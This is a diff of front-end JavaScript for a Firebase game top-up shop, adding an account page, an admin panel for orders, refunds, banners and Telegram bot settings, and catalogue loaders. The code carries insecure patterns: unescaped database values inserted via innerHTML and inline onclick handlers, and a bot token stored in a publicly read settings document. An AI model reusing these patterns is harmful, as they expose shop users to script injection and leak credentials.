+                const tgUname = data.telegramUsername || "Not Assigned Yet";
+
+                document.getElementById('header-balance').innerText = userBalance;
+                document.getElementById('topup-balance-display').innerText = userBalance.toFixed(2);
+
+                const imgEl = document.getElementById('acc-profile-img');
+                const initialEl = document.getElementById('profile-initial');
+                if (userPhoto) {
+                    imgEl.src = userPhoto;
+                    imgEl.style.display = 'block';
+                    initialEl.style.display = 'none';
+                } else {
+                    imgEl.style.display = 'none';
+                    initialEl.style.display = 'block';
+                    initialEl.innerText = userName.charAt(0).toUpperCase();
+                }
+
+                document.getElementById('acc-profile-name').innerText = userName;
+                document.getElementById('acc-telegram-username').innerText = `Username: ${tgUname}`;
+                document.getElementById('acc-email').innerText = userEmail;
+                document.getElementById('acc-phone').innerText = userPhone;
+                document.getElementById('acc-profile-balance').innerText = userBalance;
+                document.getElementById('acc-support-pin').innerText = uid.substring(0, 6).toUpperCase();
+                updateSpinClaimButtonUI();
+            }
+        });
+    }
+
+    function calculateUserStats(uid) {
+        db.collection('orders').where('userId', '==', uid).get().then((snapshot) => {
+            let totalOrders = 0;
+            let totalSpent = 0;
+            let weeklySpent = 0;
+            const now = new Date();
+            const oneWeekAgo = new Date(now.getTime() - 7 * 24 * 60 * 60 * 1000);
+
+            snapshot.forEach((doc) => {
+                const data = doc.data();
+                totalOrders++;
+                const status = data.status ? data.status.toLowerCase() : '';
+                if (status === 'success' || status === 'complete' || status === 'completed' || status === 'pending') {
+                    const price = parseInt(data.price || 0);
+                    totalSpent += price;
+                    if (data.date) {
+                        const orderDate = data.date.toDate ? data.date.toDate() : new Date(data.date);
+                        if (orderDate >= oneWeekAgo) weeklySpent += price;
+                    }
+                }
+            });
+
+            document.getElementById('acc-total-orders').innerText = totalOrders;
+            document.getElementById('acc-total-spent').innerText = totalSpent;
+            document.getElementById('acc-weekly-spent').innerText = weeklySpent;
+        });
+    }
+
+    // ============================================================
+    // ADMIN PANEL LOGIC
+    // ============================================================
+    function openAdminPanel() {
+        document.querySelectorAll('main > section').forEach(s => {
+            s.style.display = 'none';
+            s.classList.remove('active');
+        });
+        const adminSec = document.getElementById('admin-sec');
+        adminSec.style.display = 'block';
+        adminSec.classList.add('active');
+
+        document.getElementById('auth-sec').classList.remove('active');
+        document.getElementById('main-content').style.display = 'block';
+        document.querySelector('.app-footer').style.display = 'none';
+        document.querySelector('.bottom-nav').style.display = 'none';
+
+        document.getElementById('admin-spin-items-input').value = spinItems.join(", ");
+        document.getElementById('admin-tg-bot-token').value = telegramBotConfig.botToken || "";
+        document.getElementById('admin-tg-chat-id').value = telegramBotConfig.chatId || "";
+        document.getElementById('admin-tg-prefix').value = telegramBotConfig.prefix || "user_";
+
+        document.getElementById('admin-logo-url').value = globalSettingsCache.logoUrl || '';
+        document.getElementById('admin-site-name').value = globalSettingsCache.siteName || 'IASAN TOPUP';
+        document.getElementById('admin-site-sub').value = globalSettingsCache.siteSub || 'FREE FIRE';
+        previewAdminLogo();
+
+        loadAdminOrders();
+        loadAdminBanners();
+        renderAdminGamesPhotoList();
+        window.scrollTo(0, 0);
+    }
+
+    function exitAdminPanel() {
+        isAdminLoggedIn = false;
+        if (currentUser) {
+            document.getElementById('header-avatar').innerHTML = `<img src="${currentUser.photoURL || 'https://www.gravatar.com/avatar/00000000000000000000000000000000?d=mp&f=y'}" alt="Avatar">`;
+        } else {
+            document.getElementById('header-avatar').innerHTML = '<i class="fas fa-user"></i>';
+        }
+        showSec('home');
+    }
+
+    function switchAdminTab(tab) {
+        ['orders', 'spin', 'top', 'pay'].forEach(t => {
+            const el = document.getElementById('admin-tab-' + t);
+            const btn = document.getElementById('tab-btn-' + t);
+            if (el) el.style.display = (t === tab) ? 'block' : 'none';
+            if (btn) btn.classList.toggle('active', t === tab);
+        });
+        if (tab === 'top') renderAdminGamesPhotoList();
+        if (tab === 'pay') populateAdminPaymentAndSettings();
+    }
+
+    async function populateAdminPaymentAndSettings() {
+        try {
+            const payDoc = await db.collection('admin').doc('payment').get();
+            const payData = payDoc.exists ? payDoc.data() : {};
+            document.getElementById('admin-pay-bkash').value = payData.bkash || '';
+            document.getElementById('admin-pay-nagad').value = payData.nagad || '';
+            document.getElementById('admin-pay-rocket').value = payData.rocket || '';
+        } catch (e) {}
+
+        document.getElementById('admin-notice-input').value = globalSettingsCache.notice || '';
+        document.getElementById('admin-wa-input').value = globalSettingsCache.whatsapp || '';
+        document.getElementById('admin-tg-link-input').value = globalSettingsCache.telegram || '';
+    }
+
+    async function saveAdminPaymentNumbers() {
+        const bkash = document.getElementById('admin-pay-bkash').value.trim();
+        const nagad = document.getElementById('admin-pay-nagad').value.trim();
+        const rocket = document.getElementById('admin-pay-rocket').value.trim();
+
+        await db.collection('admin').doc('payment').set({
+            bkash: bkash,
+            nagad: nagad,
+            rocket: rocket
+        }, { merge: true });
+
+        Swal.fire('Saved!', 'bKash, Nagad ও Rocket নম্বর সেভ হয়েছে।', 'success');
+    }
+
+    async function saveNoticeAndSupportSettings() {
+        const notice = document.getElementById('admin-notice-input').value.trim();
+        const whatsapp = document.getElementById('admin-wa-input').value.trim();
+        const telegram = document.getElementById('admin-tg-link-input').value.trim();
+
+        await db.collection('settings').doc('general').set({
+            notice: notice,
+            whatsapp: whatsapp,
+            telegram: telegram
+        }, { merge: true });
+
+        Swal.fire('Saved!', 'Notice এবং Support লিংক আপডেট হয়েছে।', 'success');
+    }
+
+    function exportHtmlDataJson() {
+        try {
+            const dbRaw = localStorage.getItem('IASAN_MANUAL_OFFLINE_DB_V2') || '{}';
+            const spinsRaw = localStorage.getItem('IASAN_DAILY_SPINS_V1') || '{}';
+            const payload = JSON.stringify({
+                exportedAt: new Date().toISOString(),
+                db: JSON.parse(dbRaw),
+                dailySpins: JSON.parse(spinsRaw)
+            }, null, 2);
+            const blob = new Blob([payload], { type: 'application/json' });
+            const url = URL.createObjectURL(blob);
+            const a = document.createElement('a');
+            a.href = url;
+            a.download = `iasan-topup-backup-${getTodayDateKey()}.json`;
+            a.click();
+            URL.revokeObjectURL(url);
+            Swal.fire('Exported!', 'সব সেটিংস, অর্ডার ও স্পিন ডেটা JSON ফাইলে ডাউনলোড হয়েছে।', 'success');
+        } catch (e) {
+            Swal.fire('Error', e.message, 'error');
+        }
+    }
+
+    function resetTodaySpinLimits() {
+        try {
+            localStorage.removeItem('IASAN_DAILY_SPINS_V1');
+            Swal.fire('Reset Done!', 'আজকের সব অ্যাকাউন্টের ডেইলি স্পিন লিমিট রিসেট করা হয়েছে।', 'success');
+        } catch (e) {
+            Swal.fire('Error', e.message, 'error');
+        }
+    }
+
+    function saveSpinItemsConfig() {
+        const raw = document.getElementById('admin-spin-items-input').value || "";
+        const parsed = raw.split(",").map(s => s.trim()).filter(Boolean);
+        if (parsed.length < 2) {
+            return Swal.fire('Warning', 'কমপক্ষে ২টি স্পিন আইটেম দিন।', 'warning');
+        }
+        spinItems = parsed;
+        drawSpinWheel();
+
+        db.collection('settings').doc('general').set({
+            spinItems: parsed
+        }, { merge: true }).then(() => {
+            Swal.fire('Saved!', 'স্পিন আইটেমগুলো আপডেট হয়েছে।', 'success');
+        }).catch(() => {
+            Swal.fire('Updated Locally', 'স্পিন আইটেমগুলো হুইলে আপডেট করা হয়েছে।', 'success');
+        });
+    }
+
+    function saveTelegramBotConfig() {
+        const botToken = document.getElementById('admin-tg-bot-token').value.trim();
+        const chatId = document.getElementById('admin-tg-chat-id').value.trim();
+        const prefix = document.getElementById('admin-tg-prefix').value.trim() || "user_";
+
+        telegramBotConfig = { botToken, chatId, prefix };
+
+        db.collection('settings').doc('general').set({
+            telegramBotToken: botToken,
+            telegramChatId: chatId,
+            telegramUsernamePrefix: prefix
+        }, { merge: true }).then(() => {
+            Swal.fire('Saved!', 'Telegram Auto Bot সেটিংস সেভ হয়েছে।', 'success');
+        }).catch(() => {
+            Swal.fire('Saved Locally', 'Telegram Auto Bot সেটিংস আপডেট করা হয়েছে।', 'success');
+        });
+    }
+
+    function loadAdminOrders() {
+        const list = document.getElementById('admin-orders-list');
+        const countBadge = document.getElementById('admin-pending-count');
+
+        db.collection('orders').orderBy('date', 'desc').limit(50).onSnapshot((snapshot) => {
+            if (snapshot.empty) {
+                countBadge.innerText = '0';
+                list.innerHTML = `<div style="text-align:center;padding:30px;color:var(--text-light);background:white;border-radius:12px;">কোনো অর্ডার পাওয়া যায়নি</div>`;
+                return;
+            }
+
+            let pendingCount = 0;
+            list.innerHTML = '';
+
+            snapshot.forEach(doc => {
+                const o = doc.data();
+                const oid = doc.id;
+                const status = (o.status || 'pending').toLowerCase();
+                if (status === 'pending' || status === 'processing') pendingCount++;
+
+                let badgeClass = 'status-pending';
+                let badgeLabel = 'Pending';
+                if (['success', 'complete', 'completed'].includes(status)) {
+                    badgeClass = 'status-done';
+                    badgeLabel = 'Confirmed';
+                } else if (['cancel', 'cancelled', 'rejected'].includes(status)) {
+                    badgeClass = 'status-cancel';
+                    badgeLabel = 'Cancelled';
+                }
+
+                let dateStr = 'N/A';
+                if (o.date && o.date.toDate) {
+                    dateStr = o.date.toDate().toLocaleString('en-US', { month: 'short', day: 'numeric', hour: 'numeric', minute: 'numeric', hour12: true });
+                }
+
+                const safeGame = encodeURIComponent(o.gameName || 'TopUp');
+                const safeProd = encodeURIComponent(o.productName || 'Package');
+                const safePlayer = encodeURIComponent(o.playerId || 'N/A');
+                const safeEmail = encodeURIComponent(o.userName || 'N/A');
+                const safeUname = encodeURIComponent(o.telegramUsername || 'N/A');
+                const safeDate = encodeURIComponent(dateStr);
+
+                list.innerHTML += `
+                    <div class="admin-order-card">
+                        <div style="display:flex;justify-content:space-between;align-items:flex-start;margin-bottom:6px;">
+                            <div>
+                                <h4 style="font-size:14px;font-weight:800;color:var(--text-dark);">${o.gameName || 'TopUp'}</h4>
+                                <p style="font-size:11.5px;color:var(--text-muted);">${o.productName || ''} • <strong style="color:var(--primary);">৳${o.price || 0}</strong></p>
+                            </div>
+                            <span class="status-badge ${badgeClass}">${badgeLabel}</span>
+                        </div>
+                        <div class="admin-order-details-box">
+                            <div class="admin-detail-row"><span>Order ID:</span><strong>#${oid}</strong></div>
+                            <div class="admin-detail-row"><span>Player / UID Info:</span><strong style="color:var(--primary);">${o.playerId || 'N/A'}</strong></div>
+                            <div class="admin-detail-row"><span>User Gmail:</span><strong>${o.userName || 'N/A'}</strong></div>
+                            <div class="admin-detail-row"><span>Account UID/User:</span><strong>${o.telegramUsername || 'N/A'}</strong></div>
+                            <div class="admin-detail-row"><span>Order Type:</span><strong>${o.type || 'uid'}</strong></div>
+                            <div class="admin-detail-row"><span>Time:</span><strong>${dateStr}</strong></div>
+                        </div>
+                        <div class="admin-order-actions">
+                            <button class="btn-confirm" onclick="adminUpdateOrderStatus('${oid}', 'success', '${o.userId || ''}', ${o.price || 0}, '${status}', '${safeGame}', '${safeProd}', '${safePlayer}', '${safeEmail}', '${safeUname}', '${safeDate}')">
+                                <i class="fas fa-check-circle"></i> Confirm Details
+                            </button>
+                            <button class="btn-cancel" onclick="adminUpdateOrderStatus('${oid}', 'cancelled', '${o.userId || ''}', ${o.price || 0}, '${status}', '${safeGame}', '${safeProd}', '${safePlayer}', '${safeEmail}', '${safeUname}', '${safeDate}')">
+                                <i class="fas fa-times-circle"></i> Cancel Order
+                            </button>
+                        </div>
+                    </div>
+                `;
+            });
+
+            countBadge.innerText = pendingCount;
+        });
+    }
+
+    async function adminUpdateOrderStatus(orderId, newStatus, userId, price, oldStatus, encGame = '', encProd = '', encPlayer = '', encEmail = '', encUname = '', encDate = '') {
+        const gName = decodeURIComponent(encGame || 'TopUp');
+        const pName = decodeURIComponent(encProd || 'Package');
+        const plId = decodeURIComponent(encPlayer || 'N/A');
+        const uEmail = decodeURIComponent(encEmail || 'N/A');
+        const uName = decodeURIComponent(encUname || 'N/A');
+        const dStr = decodeURIComponent(encDate || '');
+
+        const detailsHtml = `
+            <div style="text-align:left;font-size:12px;line-height:1.8;background:#f8fafc;padding:12px;border-radius:10px;border:1px solid #e2e8f0;">
+                <div><strong>Order ID:</strong> #${orderId}</div>
+                <div><strong>Game / Service:</strong> ${gName}</div>
+                <div><strong>Package:</strong> ${pName} (<strong>৳${price || 0}</strong>)</div>
+                <div><strong>Player / UID Info:</strong> <span style="color:#4f46e5;font-weight:700;">${plId}</span></div>
+                <div><strong>User Gmail:</strong> ${uEmail}</div>
+                <div><strong>Account UID/User:</strong> ${uName}</div>
+                <div><strong>Time:</strong> ${dStr}</div>
+            </div>
+        `;
+
+        try {
+            if (newStatus === 'success') {
+                const confirmModal = await Swal.fire({
+                    title: 'Order Details Confirmation',
+                    html: detailsHtml + '<p style="font-size:11.5px;color:#475569;margin-top:10px;">সব তথ্য ঠিক থাকলে নিচে Confirm করুন।</p>',
+                    icon: 'info',
+                    showCancelButton: true,
+                    confirmButtonText: 'Confirm Order',
+                    cancelButtonText: 'Back',
+                    confirmButtonColor: '#10b981'
+                });
+                if (!confirmModal.isConfirmed) return;
+
+                await db.collection('orders').doc(orderId).update({ status: 'success', confirmedAt: new Date().toISOString() });
+                await Swal.fire({
+                    title: 'Order Confirmed!',
+                    html: detailsHtml,
+                    icon: 'success',
+                    confirmButtonColor: '#4f46e5'
+                });
+            } else if (newStatus === 'cancelled' && oldStatus !== 'cancelled' && userId && price > 0) {
+                const res = await Swal.fire({
+                    title: 'Cancel Order?',
+                    html: detailsHtml + '<p style="font-size:12px;color:#dc2626;margin-top:8px;">অর্ডার ক্যানসেল করলে ইউজারের ওয়ালেটে ৳' + price + ' রিফান্ড হবে কি?</p>',
+                    icon: 'warning',
+                    showDenyButton: true,
+                    showCancelButton: true,
+                    confirmButtonText: 'Cancel + Refund',
+                    denyButtonText: 'Only Cancel',
+                    confirmButtonColor: '#ef4444'
+                });
+                if (res.isDismissed) return;
+                await db.collection('orders').doc(orderId).update({ status: 'cancelled' });
+                if (res.isConfirmed) {
+                    await db.collection('users').doc(userId).update({
+                        balance: firebase.firestore.FieldValue.increment(Number(price))
+                    });
+                }
+                Swal.fire({ toast: true, icon: 'success', title: 'Order Cancelled!', position: 'top', showConfirmButton: false, timer: 1500 });
+            } else {
+                await db.collection('orders').doc(orderId).update({ status: newStatus });
+                Swal.fire({ toast: true, icon: 'success', title: 'Status Updated!', position: 'top', showConfirmButton: false, timer: 1500 });
+            }
+        } catch (err) {
+            Swal.fire('Error', err.message, 'error');
+        }
+    }
+
+    function previewAdminLogo() {
+        const url = document.getElementById('admin-logo-url').value.trim();
+        const img = document.getElementById('admin-logo-preview');
+        const ph = document.getElementById('admin-logo-placeholder');
+        if (url) {
+            img.src = url;
+            img.style.display = 'block';
+            ph.style.display = 'none';
+        } else {
+            img.style.display = 'none';
+            ph.style.display = 'block';
+        }
+    }
+
+    function saveTopHeaderSettings() {
+        const logoUrl = document.getElementById('admin-logo-url').value.trim();
+        const siteName = document.getElementById('admin-site-name').value.trim() || 'IASAN TOPUP';
+        const siteSub = document.getElementById('admin-site-sub').value.trim() || 'FREE FIRE';
+
+        db.collection('settings').doc('general').set({
+            logoUrl: logoUrl,
+            siteName: siteName,
+            siteSub: siteSub
+        }, { merge: true }).then(() => {
+            Swal.fire('Updated!', 'Top header updated.', 'success');
+        }).catch(err => Swal.fire('Error', err.message, 'error'));
+    }
+
+    function loadAdminBanners() {
+        const list = document.getElementById('admin-banners-list');
+        db.collection('banners').onSnapshot((snap) => {
+            if (snap.empty) {
+                list.innerHTML = `<p style="font-size:11px;color:var(--text-light);text-align:center;">কোনো ব্যানার ছবি নেই</p>`;
+                return;
+            }
+            list.innerHTML = '';
+            snap.forEach(doc => {
+                const b = doc.data();
+                list.innerHTML += `
+                    <div style="border:1px solid var(--border);border-radius:10px;padding:10px;margin-bottom:10px;background:#f9fafb;">
+                        <div class="photo-preview-box" style="height:95px;">
+                            <img src="${b.image || ''}" onerror="this.src='https://placehold.co/400x160?text=Invalid+Image+Link'">
+                        </div>
+                        <div style="display:flex;gap:6px;">
+                            <input type="text" id="banner-inp-${doc.id}" class="form-input" style="padding:8px 10px;font-size:11px;" value="${b.image || ''}">
+                            <button onclick="updateBannerPhoto('${doc.id}')" style="background:#16a34a;color:white;border:none;border-radius:8px;padding:0 12px;font-size:11px;font-weight:700;cursor:pointer;">Save</button>
+                            <button onclick="deleteBannerPhoto('${doc.id}')" style="background:#dc2626;color:white;border:none;border-radius:8px;padding:0 10px;font-size:11px;cursor:pointer;"><i class="fas fa-trash"></i></button>
+                        </div>
+                    </div>
+                `;
+            });
+        });
+    }
+
+    function addNewBannerPhoto() {
+        const url = document.getElementById('admin-new-banner-url').value.trim();
+        if (!url) return Swal.fire('Warning', 'Please paste a photo link first!', 'warning');
+        db.collection('banners').add({ image: url, createdAt: new Date() }).then(() => {
+            document.getElementById('admin-new-banner-url').value = '';
+            Swal.fire({ toast: true, icon: 'success', title: 'Banner Added!', position: 'top', showConfirmButton: false, timer: 1500 });
+        });
+    }
+
+    function updateBannerPhoto(docId) {
+        const newUrl = document.getElementById('banner-inp-' + docId).value.trim();
+        if (!newUrl) return;
+        db.collection('banners').doc(docId).update({ image: newUrl }).then(() => {
+            Swal.fire({ toast: true, icon: 'success', title: 'Banner Updated!', position: 'top', showConfirmButton: false, timer: 1500 });
+        });
+    }
+
+    function deleteBannerPhoto(docId) {
+        db.collection('banners').doc(docId).delete();
+    }
+
+    function renderAdminGamesPhotoList() {
+        const container = document.getElementById('admin-games-photo-list');
+        const games = Object.values(gamesData);
+        if (!games.length) {
+            container.innerHTML = `<p style="font-size:12px;color:var(--text-light);text-align:center;">No games found.</p>`;
+            return;
+        }
+        container.innerHTML = '';
+        games.forEach(g => {
+            container.innerHTML += `
+                <div style="border:1px solid var(--border);border-radius:10px;padding:12px;margin-bottom:12px;background:#f9fafb;">
+                    <div style="display:flex;align-items:center;gap:10px;margin-bottom:8px;">
+                        <img id="g-prev-${g.id}" src="${g.image || ''}" style="width:48px;height:48px;border-radius:8px;object-fit:cover;border:1px solid #cbd5e1;" onerror="this.src='https://placehold.co/100?text=No+Img'">
+                        <div>
+                            <h4 style="font-size:13px;font-weight:700;">${g.name}</h4>
+                            <span style="font-size:10px;color:var(--text-light);">ID: ${g.id}</span>
+                        </div>
+                    </div>
+                    <div style="display:flex;gap:6px;">
+                        <input type="text" id="g-url-${g.id}" class="form-input" style="padding:8px 10px;font-size:11px;" value="${g.image || ''}" placeholder="Paste new image URL" oninput="document.getElementById('g-prev-${g.id}').src=this.value">
+                        <button onclick="updateGamePhotoUrl('${g.id}')" style="background:var(--primary);color:white;border:none;border-radius:8px;padding:0 14px;font-size:11px;font-weight:700;cursor:pointer;">Update</button>
+                    </div>
+                </div>
+            `;
+        });
+    }
+
+    function updateGamePhotoUrl(gameId) {
+        const newUrl = document.getElementById('g-url-' + gameId).value.trim();
+        if (!newUrl) return;
+        db.collection('services').doc(gameId).update({ image: newUrl }).then(() => {
+            Swal.fire({ toast: true, icon: 'success', title: 'Game Photo Updated!', position: 'top', showConfirmButton: false, timer: 1500 });
+        });
+    }
+
+    // ============================================================
+    // SLIDER & DATA LOADERS
+    // ============================================================
+    let sliderIdx = 0;
+    let sliderInterval;
+    const sliderWrapper = document.getElementById('slider-wrapper');
+    const sliderDots = document.getElementById('slider-dots');
+
+    function initSlider() {
+        const slides = sliderWrapper.querySelectorAll('img');
+        if (slides.length <= 1) {
+            if (sliderInterval) clearInterval(sliderInterval);
+            return;
+        }
+        sliderDots.innerHTML = '';
+        slides.forEach((_, i) => {
+            const dot = document.createElement('span');
+            if (i === 0) dot.classList.add('active');
+            dot.onclick = () => goToSlide(i);
+            sliderDots.appendChild(dot);
+        });
+        if (sliderInterval) clearInterval(sliderInterval);
+        sliderInterval = setInterval(() => {
+            sliderIdx = (sliderIdx + 1) % slides.length;
+            goToSlide(sliderIdx);
+        }, 3500);
+    }
+
+    function goToSlide(idx) {
+        sliderIdx = idx;
+        sliderWrapper.style.transform = `translateX(-${idx * 100}%)`;
+        document.querySelectorAll('#slider-dots span').forEach((dot, i) => {
+            dot.classList.toggle('active', i === idx);
+        });
+    }
+
+    function loadGlobalSettings() {
+        db.collection("settings").doc("general").onSnapshot((doc) => {
+            if (doc.exists) {
+                const data = doc.data();
+                globalSettingsCache = data;
+                isAutoPayEnabled = data.autoPayEnabled !== false;
+
+                if (Array.isArray(data.spinItems) && data.spinItems.length >= 2) {
+                    spinItems = data.spinItems;
+                } else {
+                    spinItems = [...defaultSpinItems];
+                }
+                drawSpinWheel();
+
+                telegramBotConfig = {
+                    botToken: data.telegramBotToken || "",
+                    chatId: data.telegramChatId || "",
+                    prefix: data.telegramUsernamePrefix || "user_"
+                };
+
+                const logoBox = document.getElementById('header-logo-box');
+                if (data.logoUrl && data.logoUrl.trim()) {
+                    logoBox.innerHTML = `<img src="${data.logoUrl}" alt="Logo" onerror="this.parentElement.innerHTML='IT'">`;
+                } else {
+                    logoBox.innerHTML = 'IT';
+                }
+
+                const brandName = data.siteName || getBrandName();
+                const brandSub = data.siteSub || 'FREE FIRE';
+                document.getElementById('header-brand-title').innerText = brandName;
+                document.getElementById('header-brand-sub').innerText = brandSub;
+                document.title = brandName + " : " + brandSub;
+
+                if (data.notice && data.notice.trim()) {
+                    document.getElementById('notice-bar').style.display = 'flex';
+                    document.getElementById('notice-text').innerHTML = `<span>${data.notice}</span>`;
+                } else {
+                    document.getElementById('notice-bar').style.display = 'none';
+                }
+
+                const waNum = data.whatsapp ? String(data.whatsapp).replace(/\s/g, '') : "0";
+                const tgLink = data.telegram || "#";
+                const fbLink = data.facebook || "#";
+                const ytLink = data.youtube || "#";
+                const waLink = `https://wa.me/${waNum}`;
+
+                document.getElementById('link-whatsapp').href = waLink;
+                document.getElementById('link-telegram').href = tgLink;
+                document.getElementById('footer-fb').href = fbLink;
+                document.getElementById('footer-tg').href = tgLink;
+                document.getElementById('footer-yt').href = ytLink;
+                document.getElementById('footer-mail').href = `mailto:${data.email || ''}`;
+
+                if (data.howToAddMoney) {
+                    document.getElementById('tutorial-video-box').style.display = 'block';
+                    document.getElementById('new-tutorial-video').src = `https://www.youtube.com/embed/${data.howToAddMoney}`;
+                }
+            } else {
+                spinItems = [...defaultSpinItems];
+                drawSpinWheel();
+            }
+
+            document.getElementById('footer-credit').innerHTML =
+                `© ${new Date().getFullYear()} ${getBrandName()} | All Rights Reserved | Developed By ${getDevName()}`;
+        });
+    }
+
+    function loadGamesAndCategories() {
+        const listContainer = document.getElementById('services-list');
+        const noDataEl = document.getElementById('home-no-data');
+        const titleEl = document.getElementById('regular-topup-title');
+
+        db.collection("categories").orderBy("slot").onSnapshot((categoriesSnap) => {
+            db.collection("services").onSnapshot((servicesSnap) => {
+                listContainer.innerHTML = '';
+                gamesData = {};
+
+                if (servicesSnap.empty) {
+                    listContainer.innerHTML = '';
+                    noDataEl.style.display = 'block';
+                    titleEl.style.display = 'none';
+                    return;
+                }
+
+                noDataEl.style.display = 'none';
+                titleEl.style.display = 'block';
+
+                const categoriesMap = new Map();
+                categoriesSnap.forEach(doc => {
+                    categoriesMap.set(doc.id, { ...doc.data(), games: [] });
+                });
+
+                let uncategorizedGames = [];
+                servicesSnap.forEach(doc => {
+                    const game = { id: doc.id, ...doc.data() };
+                    gamesData[doc.id] = game;
+                    if (game.categoryId && categoriesMap.has(game.categoryId)) {
+                        categoriesMap.get(game.categoryId).games.push(game);
+                    } else {
+                        uncategorizedGames.push(game);
+                    }
+                });
+
+                document.querySelectorAll('.dynamic-cat-title, .dynamic-cat-grid').forEach(el => el.remove());
+
+                let hasGames = false;
+                let insertBeforeEl = listContainer;
+
+                categoriesMap.forEach((category) => {
+                    if (category.games.length > 0) {
+                        hasGames = true;
+                        const catTitle = document.createElement('h2');
+                        catTitle.className = 'section-title dynamic-cat-title';
+                        catTitle.textContent = category.name;
+                        insertBeforeEl.parentNode.insertBefore(catTitle, insertBeforeEl);
+
+                        const catGrid = document.createElement('div');
+                        catGrid.className = 'game-grid dynamic-cat-grid';
+                        category.games.forEach(item => {
+                            catGrid.innerHTML += `
+                                <div class="game-card" onclick="openTopUpPage('${item.id}', '${item.name.replace(/'/g, "'")}', '${item.image}')">
+                                    <img src="${item.image}" alt="${item.name}" onerror="this.src='https://placehold.co/200?text=No+Image'">
+                                    <p>${item.name}</p>
+                                </div>`;
+                        });
+                        insertBeforeEl.parentNode.insertBefore(catGrid, insertBeforeEl);
+                    }
+                });
+
+                if (uncategorizedGames.length > 0) {
+                    hasGames = true;
+                    uncategorizedGames.forEach(item => {
+                        listContainer.innerHTML += `
+                            <div class="game-card" onclick="openTopUpPage('${item.id}', '${item.name.replace(/'/g, "'")}', '${item.image}')">
+                                <img src="${item.image}" alt="${item.name}" onerror="this.src='https://placehold.co/200?text=No+Image'">
+                                <p>${item.name}</p>
+                            </div>`;
+                    });
+                }
+
+                if (!hasGames) {
+                    noDataEl.style.display = 'block';
+                    titleEl.style.display = 'none';
+                }
+
+                if (isAdminLoggedIn) {
+                    renderAdminGamesPhotoList();
+                }
+            });
+        });
+    }
+
+    function loadBanners() {
+        db.collection("banners").onSnapshot((snapshot) => {
+            const wrapper = document.getElementById('slider-wrapper');
+            const dots = document.getElementById('slider-dots');
+            wrapper.innerHTML = '';
+            dots.innerHTML = '';
+
+            if (snapshot.empty) {
+                wrapper.innerHTML = `<div class="no-banner-placeholder">No banners available</div>`;
+                return;
+            }
+
+            let slidesHTML = '';
+            snapshot.forEach((doc) => {
+                if (doc.data().image) {
+                    slidesHTML += `<img src="${doc.data().image}" alt="Banner" onerror="this.src='https://placehold.co/480x165?text=Banner'">`;
+                }
+            });
+
+            if (slidesHTML) {
+                wrapper.innerHTML = slidesHTML;
+                initSlider();
+            } else {
+                wrapper.innerHTML = `<div class="no-banner-placeholder">No banners available</div>`;
+            }
+        });
+    }
+
+    function loadRecentOrdersGlobal() {
+        const container = document.getElementById('latest-orders-list');
+        const containerWrapper = document.getElementById('recent-orders-container');
+
+        db.collection('orders').orderBy('date', 'desc').limit(10)
+            .onSnapshot((snapshot) => {
+                if (snapshot.empty) {
+                    containerWrapper.style.display = 'none';
+                    return;
+                }
+                containerWrapper.style.display = 'block';
+                container.innerHTML = "";
+                snapshot.forEach(doc => {
+                    const data = doc.data();
+                    let displayName = "Customer";
+                    if (data.telegramUsername) {
+                        displayName = data.telegramUsername;
+                    } else if (data.userName) {
+                        displayName = data.userName.includes('@') ? data.userName.split('@')[0] : data.userName;
+                    }
+                    const firstChar = displayName.charAt(0).toUpperCase();
+                    let statusText = (data.status || 'pending').toLowerCase();
+                    let statusClass = 'status-done';
+                    let statusLabel = 'Done';
+
+                    if (['success', 'complete', 'completed'].includes(statusText)) {
+                        statusClass = 'status-done';
+                        statusLabel = 'Done';
+                    } else if (['pending', 'processing'].includes(statusText)) {
+                        statusClass = 'status-pending';
+                        statusLabel = 'Pending';
+                    } else if (['cancel', 'cancelled', 'rejected'].includes(statusText)) {
+                        statusClass = 'status-cancel';
+                        statusLabel = 'Cancelled';
+                    } else {
+                        statusClass = 'status-pending';
+                        statusLabel = statusText;
+                    }
+
+                    container.innerHTML += `
+                        <div class="order-card">
+                            <div class="order-user">
+                                <div class="order-avatar">${firstChar}</div>
+                                <div class="order-info">
+                                    <h4>${displayName}</h4>
+                                    <p>${data.productName || 'Product'} - ৳${data.price || 0}</p>
+                                </div>
+                            </div>
+                            <div class="status-badge ${statusClass}"><i class="fas fa-check-circle"></i> ${statusLabel}</div>
+                        </div>`;
+                });
+            });
+    }
+
+    // ============================================================
+    // TOPUP & PAYMENT
+    // ============================================================
+    function openTopUpPage(gameId, gameName, gameImg) {
+        selectedGameId = gameId;
+        selectedGameName = gameName;
+        selectedProduct = null;
+        selectedGameType = gamesData[gameId]?.type || 'uid';
+
+        selectPaymentOption('wallet');
+        isDirectBuy = false;
+        document.getElementById('related-products-section').classList.add('hidden');
+
+        document.getElementById('topup-game-title').innerText = gameName;
+        document.getElementById('topup-game-img').src = gameImg;
+        document.getElementById('game-player-id').value = "";
+
+        const playerSection = document.getElementById('player-id-section');
+        playerSection.style.display = (selectedGameType === 'code') ? 'none' : 'block';
+
+        if (selectedGameType === 'code') {
+            document.getElementById('topup-sub-title').innerText = gameName + " (Instant Voucher)";
+        } else if (selectedGameType === 'auto-topup') {
+            document.getElementById('topup-sub-title').innerText = gameName + " (Auto Delivery)";
+        } else {
+            document.getElementById('topup-sub-title').innerText = gameName + " (Player ID)";
+        }
+
+        const rulesBox = document.getElementById('game-rules-box');
+        const rulesText = document.getElementById('game-rules-text');
+        if (gamesData[gameId] && gamesData[gameId].rules) {
+            rulesText.innerHTML = gamesData[gameId].rules.replace(/\n/g, '<br>');
+            rulesBox.style.display = 'block';
+        } else {
+            rulesBox.style.display = 'none';
+        }
+
+        showSec('topup');
+
+        const grid = document.getElementById('products-grid');
+        const loader = document.getElementById('product-loader');
+        grid.innerHTML = "";
+        loader.classList.remove('hidden');
+
+        db.collection('services').doc(gameId).collection('products').orderBy('price', 'asc').get()
+            .then((snapshot) => {
+                loader.classList.add('hidden');
+                if (snapshot.empty) {
+                    grid.innerHTML = `<div style="grid-column: span 2;text-align:center;color:#9ca3af;padding:20px;">No packages available</div>`;
+                    return;
+                }
+                snapshot.forEach(doc => {
+                    const prod = doc.data();
+                    const card = document.createElement('div');
+                    card.className = "product-card";
+                    card.dataset.productId = doc.id;
+                    card.onclick = () => selectProduct(card, prod.name, prod.price, doc.id);
+                    card.innerHTML = `
+                        <span class="name">${prod.name}</span>
+                        <span class="price">৳${prod.price}</span>`;
+                    grid.appendChild(card);
+                });
+            });
+    }
+
+    function selectProduct(element, name, price, id) {
+        document.querySelectorAll('.product-card').forEach(el => el.classList.remove('selected'));
+        element.classList.add('selected');
